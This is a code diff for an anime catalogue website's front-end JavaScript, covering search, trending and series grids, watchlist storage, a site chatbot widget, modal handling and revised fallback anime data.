+function clearSearchInput() {
+    const input = document.getElementById('animeSearch');
+    const clearBtn = document.getElementById('clearSearchBtn');
+    const grid = document.getElementById('suggestionsGrid');
+    const status = document.getElementById('searchStatusText');
+    if (input) {
+        input.value = '';
+        input.focus();
+    }
+    if (clearBtn) clearBtn.classList.add('hidden');
+    if (grid) grid.innerHTML = '';
+    if (status) status.textContent = 'Type at least 2 characters';
+}
+
+function initSearch() {
+    const searchIconBtn = document.getElementById('searchIconBtn');
+    const searchInput = document.getElementById('animeSearch');
+    const clearBtn = document.getElementById('clearSearchBtn');
+    const suggestionsGrid = document.getElementById('suggestionsGrid');
+    const statusText = document.getElementById('searchStatusText');
+
+    if (searchIconBtn) {
+        searchIconBtn.addEventListener('click', openSearch);
+    }
+
+    if (searchInput) {
+        searchInput.addEventListener('input', (e) => {
+            const query = e.target.value.trim();
+            clearTimeout(searchTimer);
+
+            if (clearBtn) clearBtn.classList.toggle('hidden', query.length === 0);
+
+            if (query.length < 2) {
+                if (suggestionsGrid) suggestionsGrid.innerHTML = '';
+                if (statusText) statusText.textContent = 'Type at least 2 characters';
+                return;
+            }
+
+            if (statusText) statusText.textContent = 'Searching catalog...';
+            if (suggestionsGrid) {
+                suggestionsGrid.innerHTML = '<div class="col-span-full py-16 text-center text-sm text-zinc-500">Searching anime...</div>';
+            }
+
+            searchTimer = setTimeout(async () => {
+                try {
+                    const results = await searchAnimeApi(query, 18);
+                    if (results && results.length > 0) {
+                        if (statusText) statusText.textContent = `${results.length} results`;
+                        suggestionsGrid.innerHTML = results.map((anime) => createAnimeCard(anime, 'search')).join('');
+                    } else {
+                        if (statusText) statusText.textContent = '0 results';
+                        suggestionsGrid.innerHTML = '<div class="col-span-full py-16 text-center text-sm text-zinc-500">No anime matched your query.</div>';
+                    }
+                } catch {
+                    if (statusText) statusText.textContent = 'Search error';
+                    suggestionsGrid.innerHTML = '<div class="col-span-full py-16 text-center text-sm text-red-500">Search temporarily unavailable.</div>';
+                }
+            }, 400);
+        });
+    }
+}
+
+// ==================== DATA LOADING & FILTERING ====================
+
+async function filterTrending(format, btnEl) {
+    activeTrendingFilter = format;
+    document.querySelectorAll('.trending-filter-btn').forEach((btn) => {
+        btn.classList.remove('bg-white', 'dark:bg-zinc-800', 'text-zinc-900', 'dark:text-white', 'shadow-sm');
+        btn.classList.add('text-zinc-600', 'dark:text-zinc-400');
+    });
+    if (btnEl) {
+        btnEl.classList.add('bg-white', 'dark:bg-zinc-800', 'text-zinc-900', 'dark:text-white', 'shadow-sm');
+        btnEl.classList.remove('text-zinc-600', 'dark:text-zinc-400');
+    }
+
+    if (trendingByFormat[format]?.length > 0) {
+        renderTrendingGrid();
+        return;
+    }
+
+    const grid = document.getElementById('trendingGrid');
+    if (grid) {
+        const label = format === 'Movie' ? 'trending movies' : (format === 'TV' ? 'trending TV series' : 'trending anime');
+        grid.innerHTML = `<div class="col-span-full py-14 text-center text-sm text-zinc-500">Loading ${label}...</div>`;
+    }
+
+    try {
+        if (format === 'Movie') {
+            const items = await fetchAnimeList('trending_movies', 12);
+            trendingByFormat.Movie = (items && items.length > 0) ? items : getSampleMovies();
+        } else if (format === 'TV') {
+            const items = await fetchAnimeList('trending_tv', 12);
+            const fallbackTv = trendingItems.filter((item) => (item.type || 'TV').toLowerCase() === 'tv');
+            trendingByFormat.TV = (items && items.length > 0)
+                ? items
+                : (fallbackTv.length > 0 ? fallbackTv : getFallbackSeries().slice(0, 12));
+        } else {
+            const items = await fetchAnimeList('trending', 12);
+            trendingItems = (items && items.length > 0) ? items : getFallbackTrending();
+            trendingByFormat.all = trendingItems;
+        }
+    } catch {
+        if (format === 'Movie') {
+            trendingByFormat.Movie = getSampleMovies();
+        } else if (format === 'TV') {
+            const fallbackTv = trendingItems.filter((item) => (item.type || 'TV').toLowerCase() === 'tv');
+            trendingByFormat.TV = fallbackTv.length > 0 ? fallbackTv : getFallbackSeries().slice(0, 12);
+        } else {
+            trendingItems = getFallbackTrending();
+            trendingByFormat.all = trendingItems;
+        }
+    }
+
+    if (activeTrendingFilter === format) {
+        renderTrendingGrid();
+    }
+}
+
+function renderTrendingGrid() {
+    const grid = document.getElementById('trendingGrid');
+    if (!grid) return;
+
+    const list = trendingByFormat[activeTrendingFilter]
+        || (activeTrendingFilter === 'all'
+            ? trendingItems
+            : trendingItems.filter((item) => (item.type || 'TV').toLowerCase() === activeTrendingFilter.toLowerCase()));
+
+    if (!list || list.length === 0) {
+        grid.innerHTML = '<div class="col-span-full py-12 text-center text-sm text-zinc-500">No titles match this format filter right now.</div>';
+        return;
+    }
+
+    grid.innerHTML = list.map((anime) => createAnimeCard(anime, 'trending')).join('');
+}
+
+async function loadTrending() {
+    const grid = document.getElementById('trendingGrid');
+    if (!grid) return;
+    grid.innerHTML = '<div class="col-span-full py-14 text-center text-sm text-zinc-500">Loading trending anime...</div>';
+
+    try {
+        const items = await fetchAnimeList('trending', 12);
+        trendingItems = (items && items.length > 0) ? items : getFallbackTrending();
+    } catch {
+        trendingItems = getFallbackTrending();
+    }
+    trendingByFormat.all = trendingItems;
+    if (activeTrendingFilter === 'all') {
+        renderTrendingGrid();
+    }
+}
+
+async function loadPopularSeries() {
+    const grid = document.getElementById('seriesGrid');
+    if (!grid) return;
+    grid.innerHTML = '<div class="col-span-full py-14 text-center text-sm text-zinc-500">Loading series...</div>';
+
+    try {
+        const items = await fetchAnimeList('series', 18);
+        const list = (items && items.length > 0) ? items : getFallbackSeries();
+        grid.innerHTML = list.map((anime) => createAnimeCard(anime, 'series')).join('');
+    } catch {
+        grid.innerHTML = getFallbackSeries().map((anime) => createAnimeCard(anime, 'series')).join('');
+    }
+}
+
+async function loadMovies() {
+    const grid = document.getElementById('movieGrid');
+    if (!grid) return;
+    grid.innerHTML = '<div class="col-span-full py-14 text-center text-sm text-zinc-500">Loading movies...</div>';
+
+    try {
+        const items = await fetchAnimeList('movies', 6);
+        const list = (items && items.length > 0) ? items : getSampleMovies();
+        grid.innerHTML = list.map((anime) => createMovieCard(anime)).join('');
+    } catch {
+        grid.innerHTML = getSampleMovies().map((anime) => createMovieCard(anime)).join('');
+    }
+}
+
+// ==================== ANIME CARD TEMPLATES ====================
+
+function createAnimeCard(anime) {
+    const title = getEnglishTitle(anime);
+    const scoreNum = anime.score ? Number(anime.score) : null;
+    const scoreText = scoreNum ? scoreNum.toFixed(1) : 'N/A';
+    const ratingClass = scoreNum >= 8.5 ? 'excellent' : (scoreNum >= 7.5 ? 'good' : 'average');
+    const imageUrl = anime.images?.jpg?.large_image_url || anime.images?.jpg?.image_url || getFallbackPosterSvg(title);
+    const format = anime.type || 'TV';
+    const episodesText = anime.episodes ? `${anime.episodes} ep` : '';
+    const metaText = [format, episodesText].filter(Boolean).join(' · ');
+
+    return `
+        <div class="anime-card group cursor-pointer"
+             onclick="closeSearch(); openAnimeSelector(${Number(anime.mal_id)}, '${escapeAttrArg(title)}', '${escapeAttrArg(imageUrl)}')">
+            <div class="poster-box">
+                <img src="${escapeHtml(imageUrl)}"
+                     alt="${escapeHtml(title)}"
+                     loading="lazy"
+                     referrerpolicy="no-referrer"
+                     onerror="this.src='${getFallbackPosterSvg(title)}'">
+                ${scoreNum ? `
+                    <div class="rating-badge ${ratingClass}">
+                        <span class="rating-score">★ ${scoreText}</span>
+                    </div>
+                ` : ''}
+            </div>
+            <div class="mt-2.5 px-0.5">
+                <h3 class="font-semibold text-sm text-zinc-900 dark:text-zinc-100 group-hover:text-brand truncate transition-colors">
+                    ${escapeHtml(title)}
+                </h3>
+                <p class="text-xs text-zinc-500 dark:text-zinc-400 font-mono tabular-nums mt-0.5 truncate">${escapeHtml(metaText)}</p>
+            </div>
+        </div>
+    `;
+}
+
+function createMovieCard(anime) {
+    const title = getEnglishTitle(anime);
+    const scoreText = anime.score ? Number(anime.score).toFixed(1) : null;
+    const year = anime.year || anime.aired?.prop?.from?.year || '';
+    const imageUrl = anime.banner_image || anime.images?.jpg?.large_image_url || anime.images?.jpg?.image_url || getFallbackPosterSvg(title);
+    const metaLine = ['Movie', year ? String(year) : null, scoreText ? `★ ${scoreText}` : null].filter(Boolean).join(' · ');
+
+    return `
+        <div class="group cursor-pointer rounded-2xl overflow-hidden bg-white dark:bg-cardBg border border-zinc-200 dark:border-zinc-800 hover:border-brand/60 transition-colors"
+             onclick="openAnimeSelector(${Number(anime.mal_id)}, '${escapeAttrArg(title)}', '${escapeAttrArg(imageUrl)}')">
+            <div class="relative aspect-video bg-zinc-900 overflow-hidden">
+                <img src="${escapeHtml(imageUrl)}"
+                     alt="${escapeHtml(title)}"
+                     loading="lazy"
+                     referrerpolicy="no-referrer"
+                     onerror="this.src='${getFallbackPosterSvg(title)}'"
+                     class="w-full h-full object-cover group-hover:scale-105 transition-transform duration-500">
+                <div class="absolute inset-0 bg-gradient-to-t from-black/80 via-black/25 to-transparent"></div>
+                <div class="absolute inset-x-0 bottom-0 p-4 sm:p-5">
+                    <p class="text-[11px] font-mono text-amber-400 tabular-nums mb-1">${escapeHtml(metaLine)}</p>
+                    <h3 class="font-display text-lg sm:text-xl font-bold text-white group-hover:text-brand transition-colors line-clamp-1">
+                        ${escapeHtml(title)}
+                    </h3>
+                </div>
+            </div>
+        </div>
+    `;
+}
+
+// ==================== WATCHLIST ====================
+
+function toggleWatchlist(item) {
+    const itemId = Number(item.id);
+    const index = watchlist.findIndex((w) => Number(w.id) === itemId);
+
+    if (index === -1) {
+        watchlist.unshift({
+            ...item,
+            id: itemId,
+            addedAt: new Date().toISOString()
+        });
+        showToast('Added to Watchlist', true);
+    } else {
+        watchlist.splice(index, 1);
+        showToast('Removed from Watchlist', true);
+    }
+
+    localStorage.setItem('frontier_watchlist_pro', JSON.stringify(watchlist));
+    renderWatchlist();
+    return index === -1;
+}
+
+function renderWatchlist() {
+    const grid = document.getElementById('watchlistGrid');
+    const section = document.getElementById('watchlistSection');
+    const countEl = document.getElementById('watchlistCount');
+    if (!grid || !section) return;
+
+    if (countEl) countEl.textContent = `${watchlist.length} ${watchlist.length === 1 ? 'title' : 'titles'}`;
+
+    if (watchlist.length === 0) {
+        section.classList.add('hidden');
+        grid.innerHTML = '';
+        return;
+    }
+
+    section.classList.remove('hidden');
+    grid.innerHTML = watchlist.map((item) => {
+        const safeImg = item.img || getFallbackPosterSvg(item.title);
+        return `
+            <div class="anime-card group">
+                <div class="poster-box cursor-pointer" onclick="openAnimeSelector(${Number(item.id)}, '${escapeAttrArg(item.title)}', '${escapeAttrArg(safeImg)}')">
+                    <img src="${escapeHtml(safeImg)}" alt="${escapeHtml(item.title)}" referrerpolicy="no-referrer"
+                         onerror="this.src='${getFallbackPosterSvg(item.title)}'">
+                    <button class="watchlist-badge added" title="Remove from Watchlist" aria-label="Remove from Watchlist"
+                            onclick="event.stopPropagation(); toggleWatchlist({ id: ${Number(item.id)}, title: '${escapeAttrArg(item.title)}', img: '${escapeAttrArg(safeImg)}' })">
+                        <i class="fas fa-check"></i>
+                    </button>
+                </div>
+                <div class="mt-2.5 px-0.5">
+                    <h3 class="font-semibold text-sm text-zinc-900 dark:text-zinc-100 truncate">${escapeHtml(item.title)}</h3>
+                    <div class="flex gap-2 mt-2">
+                        <button onclick="openAnimeSelector(${Number(item.id)}, '${escapeAttrArg(item.title)}', '${escapeAttrArg(safeImg)}')"
+                                class="flex-1 bg-brand hover:bg-[#e53e20] text-white py-1.5 rounded-lg text-xs font-semibold transition-colors">
+                            Watch
+                        </button>
+                        <button onclick="openInfoPage(${Number(item.id)}, '${escapeAttrArg(item.title)}')"
+                                class="flex-1 bg-zinc-200/80 dark:bg-zinc-800 hover:bg-zinc-300 dark:hover:bg-zinc-700 text-zinc-900 dark:text-white py-1.5 rounded-lg text-xs font-semibold transition-colors">
+                            Details
+                        </button>
+                    </div>
+                </div>
+            </div>
+        `;
+    }).join('');
+}
+
+// ==================== FRONTIER'S AI CHATBOT ====================
+
+function formatAIChatText(text) {
+    const escaped = escapeHtml(text || '');
+    return escaped
+        .replace(/\*\*(.+?)\*\*/g, '<strong class="font-semibold text-zinc-950 dark:text-white">$1</strong>')
+        .replace(/\n/g, '<br>');
+}
+
+function appendAIChatMessage(role, text, options = {}) {
+    const box = document.getElementById('chatMessages');
+    if (!box) return null;
+
+    const bubble = document.createElement('div');
+    if (role === 'user') {
+        bubble.className = 'p-3 bg-brand text-white rounded-2xl rounded-br-sm ml-auto max-w-[85%] break-words text-sm leading-relaxed';
+        bubble.textContent = text;
+    } else {
+        const isError = Boolean(options.isError);
+        const isLoading = Boolean(options.isLoading);
+        bubble.className = `p-3.5 rounded-2xl rounded-bl-sm mr-auto max-w-[90%] break-words text-sm leading-relaxed ${
+            isError
+                ? 'bg-red-500/10 border border-red-500/30 text-red-700 dark:text-red-300'
+                : 'bg-zinc-100 dark:bg-zinc-900 border border-zinc-200 dark:border-zinc-800 text-zinc-800 dark:text-zinc-200'
+        }${isLoading ? ' animate-pulse' : ''}`;
+
+        if (isLoading) {
+            bubble.textContent = text;
+        } else {
+            bubble.innerHTML = formatAIChatText(text);
+        }
+    }
+
+    box.appendChild(bubble);
+    box.scrollTop = box.scrollHeight;
+    return bubble;
+}
+
+function ensureAIWelcomeMessage() {
+    const box = document.getElementById('chatMessages');
+    if (box && box.children.length === 0) {
+        appendAIChatMessage('model', "Hey! I'm **Frontier's AI** powered by Gemini. Ask me for anime recommendations, watch orders, studio facts, or spoiler-free summaries!");
+    }
+}
+
+function toggleAIChat() {
+    const win = document.getElementById('aiChatWindow');
+    const fab = document.getElementById('aiFabBtn');
+    const container = document.getElementById('aiFabContainer');
+    const hint = document.getElementById('aiFabHint');
+    if (!win) return;
+    const isOpening = !win.classList.contains('open');
+    win.classList.toggle('open');
+    if (fab) {
+        fab.classList.toggle('is-open', isOpening);
+        fab.setAttribute('aria-expanded', String(isOpening));
+    }
+    if (container) {
+        container.classList.toggle('is-open', isOpening);
+    }
+    if (isOpening && hint) {
+        hint.classList.remove('is-peeking');
+    }
+    if (isOpening) {
+        ensureAIWelcomeMessage();
+        setTimeout(() => document.getElementById('aiInput')?.focus(), 120);
+    }
+}
+
+function clearAIChat() {
+    aiChatHistory = [];
+    lastFailedAIMessage = "";
+    const box = document.getElementById('chatMessages');
+    const prompts = document.getElementById('aiQuickPrompts');
+    if (box) {
+        box.innerHTML = '';
+        ensureAIWelcomeMessage();
+    }
+    if (prompts) prompts.classList.remove('hidden');
+}
+
+function sendQuickAIPrompt(promptText) {
+    const input = document.getElementById('aiInput');
+    if (input) input.value = promptText;
+    askAI();
+}
+
+async function askAI(retryPrompt = null) {
+    if (isAiLoading) return;
+    const input = document.getElementById('aiInput');
+    const q = (retryPrompt ?? input?.value ?? '').trim();
+    if (!q) return;
+    if (!retryPrompt && input) input.value = '';
+
+    const box = document.getElementById('chatMessages');
+    const prompts = document.getElementById('aiQuickPrompts');
+    if (prompts) prompts.classList.add('hidden');
+
+    ensureAIWelcomeMessage();
+    if (!retryPrompt) {
+        appendAIChatMessage('user', q);
+    }
+
+    const loader = appendAIChatMessage('model', 'Thinking...', { isLoading: true });
+    isAiLoading = true;
+
+    try {
+        const res = await fetch('/api/ai/chat', {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({
+                message: q,
+                history: aiChatHistory
+            })
+        });
+
+        const data = await res.json().catch(() => ({}));
+        if (!res.ok) {
+            throw new Error(data.error || `Request failed (${res.status})`);
+        }
+
+        const reply = data.reply || "I couldn't generate a response. Please try again!";
+        if (loader) {
+            loader.classList.remove('animate-pulse');
+            loader.innerHTML = formatAIChatText(reply);
+        }
+        lastFailedAIMessage = "";
+        aiChatHistory.push({ role: 'user', text: q }, { role: 'model', text: reply });
+    } catch (err) {
+        lastFailedAIMessage = q;
+        if (loader) {
+            loader.className = 'p-3.5 rounded-2xl rounded-bl-sm mr-auto max-w-[90%] break-words text-sm leading-relaxed bg-red-500/10 border border-red-500/30 text-red-700 dark:text-red-300';
+            loader.innerHTML = `
+                <p>${escapeHtml(err?.message || 'Unable to reach Frontier AI. Please try again.')}</p>
+                <button onclick="this.parentElement.remove(); askAI(lastFailedAIMessage);"
+                        class="mt-2 px-3 py-1 rounded-lg bg-brand text-white text-xs font-semibold">
+                    Retry
+                </button>
+            `;
+        }
+    } finally {
+        isAiLoading = false;
+        if (box) box.scrollTop = box.scrollHeight;
+    }
+}
+
+// ==================== SUPPORT FORM ====================
+
+function initContactForm() {
+    const form = document.getElementById('tgContactForm');
+    if (!form) return;
+    form.onsubmit = (e) => {
+        e.preventDefault();
+        const name = document.getElementById('formName')?.value.trim();
+        const email = document.getElementById('formEmail')?.value.trim();
+        const msg = document.getElementById('formMessage')?.value.trim();
+        if (!name || !email || !msg) {
+            showToast('Please fill out all fields.', false);
+            return;
+        }
+        const inquiries = JSON.parse(localStorage.getItem('frontier_inquiries') || '[]');
+        inquiries.unshift({ name, email, msg, submittedAt: new Date().toISOString() });
+        localStorage.setItem('frontier_inquiries', JSON.stringify(inquiries.slice(0, 20)));
+        form.reset();
+        showToast('Message received! Thank you for reaching out.', true);
     };
 }
 
-// ==================== ADDITIONAL HELPER FUNCTIONS ====================
+// ==================== OVERLAY SCROLL & BACK HANDLING ====================
 
-// Function to ensure episode image
+function syncBodyScrollLock() {
+    const ids = ['selectorModal', 'trailerModal', 'loginModal', 'profileSettingsModal', 'watchHistoryModal', 'characterDetailModal', 'searchOverlay', 'infoPageOverlay'];
+    const anyOpen = ids.some((id) => {
+        const el = document.getElementById(id);
+        return el && !el.classList.contains('hidden');
+    });
+    document.body.classList.toggle('modal-open', anyOpen);
+}
+
+function handleEscapeAndOutsideClicks() {
+    document.addEventListener('click', (e) => {
+        const profileSection = document.getElementById('profileSection');
+        if (profileSection && !profileSection.contains(e.target)) {
+            closeProfileMenu();
+        }
+    });
+
+    ['selectorModal', 'trailerModal', 'loginModal', 'profileSettingsModal', 'watchHistoryModal', 'characterDetailModal'].forEach((id) => {
+        const modal = document.getElementById(id);
+        if (!modal) return;
+        modal.addEventListener('click', (e) => {
+            if (e.target !== modal) return;
+            if (id === 'selectorModal') closeSelector();
+            else if (id === 'trailerModal') closeTrailer();
+            else if (id === 'loginModal') closeLogin();
+            else if (id === 'profileSettingsModal') closeProfileSettings();
+            else if (id === 'watchHistoryModal') closeWatchHistory();
+            else if (id === 'characterDetailModal') closeCharacterDetail();
+        });
+    });
+
+    document.addEventListener('keydown', (e) => {
+        if (e.key !== 'Escape') return;
+        const splash = document.getElementById('introSplash');
+        if (splash && !splash.classList.contains('hidden')) return dismissIntroSplash();
+        if (!document.getElementById('characterDetailModal')?.classList.contains('hidden')) return closeCharacterDetail();
+        if (!document.getElementById('trailerModal')?.classList.contains('hidden')) return closeTrailer();
+        if (!document.getElementById('selectorModal')?.classList.contains('hidden')) return closeSelector();
+        if (!document.getElementById('profileSettingsModal')?.classList.contains('hidden')) return closeProfileSettings();
+        if (!document.getElementById('watchHistoryModal')?.classList.contains('hidden')) return closeWatchHistory();
+        if (!document.getElementById('loginModal')?.classList.contains('hidden')) return closeLogin();
+        if (!document.getElementById('searchOverlay')?.classList.contains('hidden')) return closeSearch();
+        if (!document.getElementById('infoPageOverlay')?.classList.contains('hidden')) return closeInfoPage();
+    });
+
+    window.addEventListener('popstate', () => {
+        if (!document.getElementById('trailerModal')?.classList.contains('hidden')) closeTrailer();
+        if (!document.getElementById('selectorModal')?.classList.contains('hidden')) closeSelector();
+        if (!document.getElementById('searchOverlay')?.classList.contains('hidden')) closeSearch();
+        const hash = window.location.hash;
+        if (!hash.includes('info-')) {
+            document.getElementById('infoPageOverlay')?.classList.add('hidden');
+            syncBodyScrollLock();
+        }
+    });
+}
+
+// ==================== HELPERS & FALLBACK CATALOG DATA ====================
+
 function getEpisodeImage(episode, mainImage) {
-    if (!episode.images || !episode.images.jpg || !episode.images.jpg.image_url) {
+    const imgUrl = episode?.images?.jpg?.image_url;
+    if (!imgUrl || imgUrl.includes('default.jpg') || imgUrl.includes('questionmark')) {
         return mainImage;
     }
-    
-    const imgUrl = episode.images.jpg.image_url;
-    if (imgUrl.includes('default.jpg') || imgUrl.includes('questionmark')) {
-        return mainImage;
-    }
-    
     return imgUrl;
 }
 
-// Function to clean episode data
-function cleanEpisodeData(episode, title, index) {
-    return {
-        mal_id: episode.mal_id || episode.id || index + 1,
-        title: episode.title || generateEpisodeTitle(title, episode.episode || index + 1),
-        episode: episode.episode || episode.number || index + 1,
-        images: {
-            jpg: {
-                image_url: getEpisodeImage(episode, mainAnimeImage)
-            }
-        }
-    };
-}
-
-// Function to get safe title for onclick
-function getSafeTitle(title) {
-    if (!title) return 'Episode';
-    return title.replace(/'/g, "\\'")
-                .replace(/undefined/gi, '')
-                .replace(/\s+/g, ' ')
-                .trim();
-}
-// Is code ko script.js ke start mein add karo (window.onload se pehle)
-(function() {
-    let canExit = false;
-    
-    // Hardware back button handle
-    window.addEventListener('popstate', function(e) {
-        if (!canExit) {
-            // Check for open overlays
-            const overlays = [
-                document.getElementById('infoPageOverlay'),
-                document.getElementById('selectorModal'),
-                document.getElementById('trailerModal'),
-                document.getElementById('episodePlayerModal'),
-                document.getElementById('loginModal')
-            ];
-            
-            let hasOpenOverlay = false;
-            
-            overlays.forEach(overlay => {
-                if (overlay && 
-                    (overlay.style.display === 'block' || 
-                     !overlay.classList.contains('hidden'))) {
-                    hasOpenOverlay = true;
-                }
-            });
-            
-            if (hasOpenOverlay) {
-                // Overlay close karo
-                closeAllOverlays();
-                // History mein wapas jao
-                window.history.pushState(null, '', window.location.pathname);
-            } else {
-                // Confirm exit
-                if (confirm('Press back again to exit')) {
-                    canExit = true;
-                    setTimeout(() => { canExit = false; }, 2000);
-                    window.history.back();
-                } else {
-                    window.history.pushState(null, '', window.location.pathname);
-                }
-            }
-        }
-    });
-    
-    function closeAllOverlays() {
-        document.getElementById('infoPageOverlay').style.display = 'none';
-        document.getElementById('selectorModal').classList.add('hidden');
-        document.getElementById('trailerModal').classList.add('hidden');
-        document.getElementById('episodePlayerModal').classList.add('hidden');
-        document.body.classList.remove('modal-open');
-        document.documentElement.style.overflow = 'auto';
-    }
-    
-    // Initial state push
-    window.history.replaceState(null, '', window.location.pathname);
-})();
-
-// ==================== INITIALIZATION ====================
-
-// Add to window.onload function
-window.onload = async () => {
-    // Initialize theme toggle
-    initThemeToggle();
-    
-    // Initialize user system
-    initializeUserSystem();
-    
-    // Add popstate listener for back button - IMPORTANT
-    window.addEventListener('popstate', handlePopState);
-    
-    // Check if we should open info/episodes page from URL on load
-    if (window.location.hash.includes('info-') || window.location.hash.includes('episodes-')) {
-        const match = window.location.hash.match(/(info|episodes)-(\d+)/);
-        if (match) {
-            const type = match[1];
-            const animeId = parseInt(match[2]);
-            
-            // You might want to automatically open the page based on URL
-            // For now, just clear invalid hashes
-            if (!animeId) {
-                window.history.replaceState(null, '', window.location.pathname);
-            }
-        }
-    }
-
-    // Load hero banners first
-    await loadHeroBanners();
-    
-    // **CHANGED: Sequential loading with delays to avoid API rate limit**
-    try {
-        // Load trending with delay
-        await loadTrending();
-        
-        // Add delay between requests
-        await delay(1000);
-        
-        // Load popular series
-        await loadPopularSeries();
-        
-        // Add delay
-        await delay(1000);
-        
-        // Load movies
-        await loadMovies();
-        
-    } catch (error) {
-        console.error('Error loading sections:', error);
-        // Show fallback content if API fails
-        loadFallbackContent();
-    }
-    
-    // Initialize watchlist
-    renderWatchlist();
-    
-    // Start hero auto-slide
-    startHeroAutoSlide();
-    
-    // AI input enter key
-    document.getElementById('aiInput').onkeypress = (e) => { 
-        if (e.key === 'Enter') askAI(); 
-    };
-};
-
-// **ADD THIS HELPER FUNCTION**
-function delay(ms) {
-    return new Promise(resolve => setTimeout(resolve, ms));
-}
-
-// **ADD FALLBACK CONTENT FUNCTION**
-function loadFallbackContent() {
-    console.log('Loading fallback content...');
-    
-    // Fallback trending anime
-    const fallbackTrending = getFallbackTrending();
-    document.getElementById('trendingGrid').innerHTML = fallbackTrending.map(anime => 
-        createAnimeCard(anime, 'trending')
-    ).join('');
-    
-    // Fallback series
-    const fallbackSeries = getFallbackSeries();
-    document.getElementById('seriesGrid').innerHTML = fallbackSeries.map(anime => 
-        createAnimeCard(anime, 'series')
-    ).join('');
-    
-    // Fallback movies (use existing function)
-    const fallbackMovies = getSampleMovies();
-    document.getElementById('movieGrid').innerHTML = fallbackMovies.map(anime => 
-        createMovieCard(anime)
-    ).join('');
-}
-
-// **ADD FALLBACK ANIME DATA FUNCTIONS**
 function getFallbackTrending() {
     return [
-        {
-            mal_id: 51009,
-            title: "Jujutsu Kaisen 2nd Season",
-            title_english: "Jujutsu Kaisen Season 2",
-            images: { 
-                jpg: { 
-                    large_image_url: "https://cdn.myanimelist.net/images/anime/1792/138022.jpg"
-                } 
-            },
-            score: 8.67,
-            type: "TV",
-            episodes: 23
-        },
         {
             mal_id: 52991,
             title: "Sousou no Frieren",
             title_english: "Frieren: Beyond Journey's End",
-            images: { 
-                jpg: { 
-                    large_image_url: "https://cdn.myanimelist.net/images/anime/1015/138006.jpg"
-                } 
-            },
-            score: 9.37,
+            images: { jpg: { large_image_url: "https://cdn.myanimelist.net/images/anime/1015/138006.jpg" } },
+            score: 9.3,
             type: "TV",
-            episodes: 28
+            episodes: 28,
+            genres: [{ name: "Adventure" }, { name: "Drama" }, { name: "Fantasy" }],
+            synopsis: "After a decade-long quest to defeat the Demon King, elven mage Frieren begins a new journey to understand humanity."
         },
         {
-            mal_id: 51180,
+            mal_id: 51009,
+            title: "Jujutsu Kaisen 2nd Season",
+            title_english: "Jujutsu Kaisen Season 2",
+            images: { jpg: { large_image_url: "https://cdn.myanimelist.net/images/anime/1792/138022.jpg" } },
+            score: 8.7,
+            type: "TV",
+            episodes: 23,
+            genres: [{ name: "Action" }, { name: "Supernatural" }],
+            synopsis: "Past secrets of Gojo Satoru and Geto Suguru unfold before the Shibuya Incident shakes the jujutsu world."
+        },
+        {
+            mal_id: 5114,
             title: "Fullmetal Alchemist: Brotherhood",
             title_english: "Fullmetal Alchemist: Brotherhood",
-            images: { 
-                jpg: { 
-                    large_image_url: "https://cdn.myanimelist.net/images/anime/1208/94745.jpg"
-                } 
-            },
-            score: 9.09,
+            images: { jpg: { large_image_url: "https://cdn.myanimelist.net/images/anime/1208/94745.jpg" } },
+            score: 9.1,
             type: "TV",
-            episodes: 64
+            episodes: 64,
+            genres: [{ name: "Action" }, { name: "Adventure" }, { name: "Drama" }],
+            synopsis: "Two brothers search for the Philosopher's Stone to restore their bodies after a forbidden alchemy experiment."
         },
         {
             mal_id: 1,
             title: "Cowboy Bebop",
             title_english: "Cowboy Bebop",
-            images: { 
-                jpg: { 
-                    large_image_url: "https://cdn.myanimelist.net/images/anime/4/19644.jpg"
-                } 
-            },
-            score: 8.78,
+            images: { jpg: { large_image_url: "https://cdn.myanimelist.net/images/anime/4/19644.jpg" } },
+            score: 8.8,
             type: "TV",
-            episodes: 26
+            episodes: 26,
+            genres: [{ name: "Action" }, { name: "Sci-Fi" }],
+            synopsis: "A ragtag crew of bounty hunters chases criminals across the solar system aboard the spaceship Bebop."
         },
         {
             mal_id: 1535,
             title: "Death Note",
             title_english: "Death Note",
-            images: { 
-                jpg: { 
-                    large_image_url: "https://cdn.myanimelist.net/images/anime/9/9453.jpg"
-                } 
-            },
-            score: 8.63,
+            images: { jpg: { large_image_url: "https://cdn.myanimelist.net/images/anime/9/9453.jpg" } },
+            score: 8.6,
             type: "TV",
-            episodes: 37
+            episodes: 37,
+            genres: [{ name: "Mystery" }, { name: "Psychological" }, { name: "Thriller" }],
+            synopsis: "A brilliant high school student discovers a supernatural notebook capable of ending any life whose name is written inside."
         },
         {
             mal_id: 1575,
             title: "Code Geass: Hangyaku no Lelouch",
             title_english: "Code Geass: Lelouch of the Rebellion",
-            images: { 
-                jpg: { 
-                    large_image_url: "https://cdn.myanimelist.net/images/anime/5/50331.jpg"
-                } 
-            },
-            score: 8.71,
+            images: { jpg: { large_image_url: "https://cdn.myanimelist.net/images/anime/5/50331.jpg" } },
+            score: 8.7,
             type: "TV",
-            episodes: 25
+            episodes: 25,
+            genres: [{ name: "Action" }, { name: "Mecha" }, { name: "Drama" }],
+            synopsis: "An exiled prince gains the power of absolute obedience and leads a masked rebellion against a global empire."
         }
     ];
 }
@@ -2681,54 +2472,20 @@ function getFallbackTrending() {
 function getFallbackSeries() {
     return [
         {
-            mal_id: 20,
-            title: "Naruto",
-            title_english: "Naruto",
-            images: { 
-                jpg: { 
-                    large_image_url: "https://cdn.myanimelist.net/images/anime/13/17405.jpg"
-                } 
-            },
-            score: 7.99,
-            type: "TV",
-            episodes: 220
-        },
-        {
             mal_id: 21,
             title: "One Piece",
             title_english: "One Piece",
-            images: { 
-                jpg: { 
-                    large_image_url: "https://cdn.myanimelist.net/images/anime/6/73245.jpg"
-                } 
-            },
-            score: 8.71,
+            images: { jpg: { large_image_url: "https://cdn.myanimelist.net/images/anime/6/73245.jpg" } },
+            score: 8.7,
             type: "TV",
             episodes: 1100
-        },
-        {
-            mal_id: 31964,
-            title: "Boku no Hero Academia",
-            title_english: "My Hero Academia",
-            images: { 
-                jpg: { 
-                    large_image_url: "https://cdn.myanimelist.net/images/anime/10/78745.jpg"
-                } 
-            },
-            score: 7.99,
-            type: "TV",
-            episodes: 138
         },
         {
             mal_id: 16498,
             title: "Shingeki no Kyojin",
             title_english: "Attack on Titan",
-            images: { 
-                jpg: { 
-                    large_image_url: "https://cdn.myanimelist.net/images/anime/10/47347.jpg"
-                } 
-            },
-            score: 8.54,
+            images: { jpg: { large_image_url: "https://cdn.myanimelist.net/images/anime/10/47347.jpg" } },
+            score: 8.5,
             type: "TV",
             episodes: 75
         },
